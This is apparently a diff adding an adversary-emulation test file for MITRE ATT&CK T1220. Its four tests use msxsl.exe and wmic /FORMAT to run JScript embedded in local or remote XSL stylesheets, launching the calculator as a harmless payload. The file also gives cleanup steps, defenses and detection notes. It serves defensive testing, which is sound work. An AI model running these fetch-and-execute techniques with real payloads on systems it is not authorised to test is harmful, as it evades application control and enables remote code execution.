@@ -1,0 +1,259 @@
+attack_technique: T1220
+display_name: XSL Script Processing
+tactics:
+  - stealth
+description: 'Adversaries hide script execution inside XSL stylesheets: msxsl.exe and wmic.exe /FORMAT run JScript
+  or VBScript embedded in a stylesheet, locally or from a URL, under a signed Microsoft binary.'
+defenses:
+  - Blocking msxsl.exe with application control and removing WMIC where it is not needed.
+  - Alerting on wmic /FORMAT with non-default stylesheets and on script engines loaded by wmic.exe or msxsl.exe.
+tests:
+  - id: 51b1e329-7b4c-4efc-a0c0-0f7996d271df
+    name: JScript in a local XSL stylesheet run by msxsl.exe
+    description: Transforms a local XML file with a local XSL stylesheet using Microsoft's msxsl.exe; the stylesheet's
+      embedded JScript starts the calculator.
+    source:
+      type: art
+      art_guid: ca23bfb2-023f-49c5-8802-e66997de462d
+      art_name: MSXSL Bypass using local files
+      changes: msxsl.exe and both files come from the hash-pinned manifest (ART downloads msxsl.exe from the Internet
+        Archive at run time); success checks a calculator started; cleanup stops only calculators the test started
+        and leaves the staged tools alone (ART deletes msxsl.exe).
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: msxsl
+      - tool: art-t1220-msxsl-xml
+      - tool: art-t1220-msxsl-xsl
+    execute:
+      shell: powershell
+      command: |
+        Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1220-calc.txt"
+        & "#{tool:msxsl}" "#{tool:art-t1220-msxsl-xml}" "#{tool:art-t1220-msxsl-xsl}"
+        $n = 0
+        for ($i = 0; $i -lt 15; $i++) { $n = @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { @(Get-Content "$env:TEMP\simtest-T1220-calc.txt" -ErrorAction SilentlyContinue) -notcontains [string]$_.Id }).Count; if ($n -gt 0) { break }; Start-Sleep -Seconds 1 }
+        if ($n -lt 1) { Write-Error "msxsl ran but no calculator started"; exit 1 }
+        Write-Output "the stylesheet started $n calculator process(es)"
+        exit 0
+    success_criteria: A new calculator process starts within 15 seconds.
+    cleanup:
+      shell: powershell
+      command: |
+        Start-Sleep -Seconds 2
+        $before = @(Get-Content "$env:TEMP\simtest-T1220-calc.txt" -ErrorAction SilentlyContinue)
+        @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }) | Stop-Process -Force -ErrorAction SilentlyContinue
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-T1220-calc.txt")) { exit 0 }
+        $before = @(Get-Content "$env:TEMP\simtest-T1220-calc.txt")
+        if (@(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }).Count -gt 0) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-T1220-calc.txt" -Force
+        exit 0
+    analyst_notes:
+      triage: msxsl.exe anywhere, and wmic.exe with /FORMAT pointing at a non-default .xsl (local or URL); a calculator
+        or other child process of msxsl.exe or wmic.exe; script engines (jscript.dll) loaded into them.
+      false_positives: msxsl.exe is rare outside old build systems; wmic /FORMAT with Microsoft's built-in formats
+        (csv, htable, list) is common administration.
+    references:
+      - https://attack.mitre.org/techniques/T1220/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1220/T1220.yaml
+
+  - id: 5b12e12e-ab98-4564-8341-4c08bfe2c116
+    name: JScript in a remote XSL stylesheet run by msxsl.exe
+    description: Runs msxsl.exe with an XML file and an XSL stylesheet fetched from URLs; the stylesheet's JScript
+      starts the calculator.
+    source:
+      type: art
+      art_guid: a7c3ab07-52fb-49c8-ab6d-e9c6d4a0a985
+      art_name: MSXSL Bypass using remote files
+      changes: The URLs are pinned to ART's commit (ART uses master); msxsl.exe comes from the hash-pinned manifest;
+        success checks a calculator started; cleanup stops only calculators the test started.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      xmlfile:
+        description: XML document URL.
+        type: url
+        default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1220/src/msxslxmlfile.xml
+      xslfile:
+        description: XSL stylesheet URL.
+        type: url
+        default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1220/src/msxslscript.xsl
+    dependencies:
+      - tool: msxsl
+    execute:
+      shell: powershell
+      command: |
+        Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1220-calc.txt"
+        & "#{tool:msxsl}" "#{xmlfile}" "#{xslfile}"
+        $n = 0
+        for ($i = 0; $i -lt 15; $i++) { $n = @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { @(Get-Content "$env:TEMP\simtest-T1220-calc.txt" -ErrorAction SilentlyContinue) -notcontains [string]$_.Id }).Count; if ($n -gt 0) { break }; Start-Sleep -Seconds 1 }
+        if ($n -lt 1) { Write-Error "msxsl ran but no calculator started"; exit 1 }
+        Write-Output "the stylesheet started $n calculator process(es)"
+        exit 0
+    success_criteria: A new calculator process starts within 15 seconds.
+    cleanup:
+      shell: powershell
+      command: |
+        Start-Sleep -Seconds 2
+        $before = @(Get-Content "$env:TEMP\simtest-T1220-calc.txt" -ErrorAction SilentlyContinue)
+        @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }) | Stop-Process -Force -ErrorAction SilentlyContinue
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-T1220-calc.txt")) { exit 0 }
+        $before = @(Get-Content "$env:TEMP\simtest-T1220-calc.txt")
+        if (@(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }).Count -gt 0) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-T1220-calc.txt" -Force
+        exit 0
+    analyst_notes:
+      triage: msxsl.exe anywhere, and wmic.exe with /FORMAT pointing at a non-default .xsl (local or URL); a calculator
+        or other child process of msxsl.exe or wmic.exe; script engines (jscript.dll) loaded into them. msxsl.exe
+        making HTTP requests.
+      false_positives: msxsl.exe is rare outside old build systems; wmic /FORMAT with Microsoft's built-in formats
+        (csv, htable, list) is common administration.
+    references:
+      - https://attack.mitre.org/techniques/T1220/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1220/T1220.yaml
+
+  - id: e0269dce-752b-4ec9-af34-cde6032e434d
+    name: JScript in a local XSL file run through wmic /FORMAT
+    description: Runs a WMIC query with /FORMAT pointing at a local XSL file; WMIC applies the stylesheet and its
+      JScript starts the calculator.
+    source:
+      type: art
+      art_guid: 1b237334-3e21-4a0c-8178-b8c996124988
+      art_name: WMIC bypass using local XSL file
+      changes: The stylesheet comes from the hash-pinned manifest; skipped when wmic.exe is absent (removed from current
+        Windows 11); success checks a calculator started; cleanup stops only calculators the test started.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    input_arguments:
+      wmic_command:
+        description: WMIC query to format.
+        type: string
+        default: process list
+    dependencies:
+      - tool: art-t1220-wmic-xsl
+      - check: if (Test-Path "$env:SystemRoot\System32\wbem\wmic.exe") { exit 0 } else { exit 1 }
+        shell: powershell
+        description: wmic.exe is present
+    execute:
+      shell: powershell
+      command: |
+        Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1220-calc.txt"
+        $xsl = "#{tool:art-t1220-wmic-xsl}"
+        cmd /c "wmic #{wmic_command} /FORMAT:`"$xsl`""
+        $n = 0
+        for ($i = 0; $i -lt 15; $i++) { $n = @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { @(Get-Content "$env:TEMP\simtest-T1220-calc.txt" -ErrorAction SilentlyContinue) -notcontains [string]$_.Id }).Count; if ($n -gt 0) { break }; Start-Sleep -Seconds 1 }
+        if ($n -lt 1) { Write-Error "wmic ran but no calculator started"; exit 1 }
+        Write-Output "the stylesheet started $n calculator process(es)"
+        exit 0
+    success_criteria: A new calculator process starts within 15 seconds.
+    cleanup:
+      shell: powershell
+      command: |
+        Start-Sleep -Seconds 2
+        $before = @(Get-Content "$env:TEMP\simtest-T1220-calc.txt" -ErrorAction SilentlyContinue)
+        @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }) | Stop-Process -Force -ErrorAction SilentlyContinue
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-T1220-calc.txt")) { exit 0 }
+        $before = @(Get-Content "$env:TEMP\simtest-T1220-calc.txt")
+        if (@(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }).Count -gt 0) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-T1220-calc.txt" -Force
+        exit 0
+    analyst_notes:
+      triage: msxsl.exe anywhere, and wmic.exe with /FORMAT pointing at a non-default .xsl (local or URL); a calculator
+        or other child process of msxsl.exe or wmic.exe; script engines (jscript.dll) loaded into them.
+      false_positives: msxsl.exe is rare outside old build systems; wmic /FORMAT with Microsoft's built-in formats
+        (csv, htable, list) is common administration.
+    references:
+      - https://attack.mitre.org/techniques/T1220/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1220/T1220.yaml
+
+  - id: a653e53f-8c7b-4935-8ac0-abcce701d114
+    name: JScript in a remote XSL file run through wmic /FORMAT
+    description: Runs a WMIC query with /FORMAT pointing at an XSL file on a web server (the Squiblytwo technique);
+      its JScript starts the calculator.
+    source:
+      type: art
+      art_guid: 7f5be499-33be-4129-a560-66021f379b9b
+      art_name: WMIC bypass using remote XSL file
+      changes: The URL is pinned to ART's commit; skipped when wmic.exe is absent; success checks a calculator started;
+        cleanup stops only calculators the test started.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: internet
+    input_arguments:
+      remote_xsl_file:
+        description: XSL stylesheet URL.
+        type: url
+        default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1220/src/wmicscript.xsl
+      wmic_command:
+        description: WMIC query to format.
+        type: string
+        default: process list
+    dependencies:
+      - check: if (Test-Path "$env:SystemRoot\System32\wbem\wmic.exe") { exit 0 } else { exit 1 }
+        shell: powershell
+        description: wmic.exe is present
+    execute:
+      shell: powershell
+      command: |
+        Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty Id | Set-Content "$env:TEMP\simtest-T1220-calc.txt"
+        cmd /c "wmic #{wmic_command} /FORMAT:`"#{remote_xsl_file}`""
+        $n = 0
+        for ($i = 0; $i -lt 15; $i++) { $n = @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { @(Get-Content "$env:TEMP\simtest-T1220-calc.txt" -ErrorAction SilentlyContinue) -notcontains [string]$_.Id }).Count; if ($n -gt 0) { break }; Start-Sleep -Seconds 1 }
+        if ($n -lt 1) { Write-Error "wmic ran but no calculator started"; exit 1 }
+        Write-Output "the stylesheet started $n calculator process(es)"
+        exit 0
+    success_criteria: A new calculator process starts within 15 seconds.
+    cleanup:
+      shell: powershell
+      command: |
+        Start-Sleep -Seconds 2
+        $before = @(Get-Content "$env:TEMP\simtest-T1220-calc.txt" -ErrorAction SilentlyContinue)
+        @(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }) | Stop-Process -Force -ErrorAction SilentlyContinue
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-T1220-calc.txt")) { exit 0 }
+        $before = @(Get-Content "$env:TEMP\simtest-T1220-calc.txt")
+        if (@(Get-Process -Name 'calc','Calculator','CalculatorApp','win32calc' -ErrorAction SilentlyContinue | Where-Object { $before -notcontains [string]$_.Id -and $_.Id -ne $PID }).Count -gt 0) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-T1220-calc.txt" -Force
+        exit 0
+    analyst_notes:
+      triage: msxsl.exe anywhere, and wmic.exe with /FORMAT pointing at a non-default .xsl (local or URL); a calculator
+        or other child process of msxsl.exe or wmic.exe; script engines (jscript.dll) loaded into them. wmic.exe making
+        HTTP requests.
+      false_positives: msxsl.exe is rare outside old build systems; wmic /FORMAT with Microsoft's built-in formats
+        (csv, htable, list) is common administration.
+    references:
+      - https://attack.mitre.org/techniques/T1220/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1220/T1220.yaml
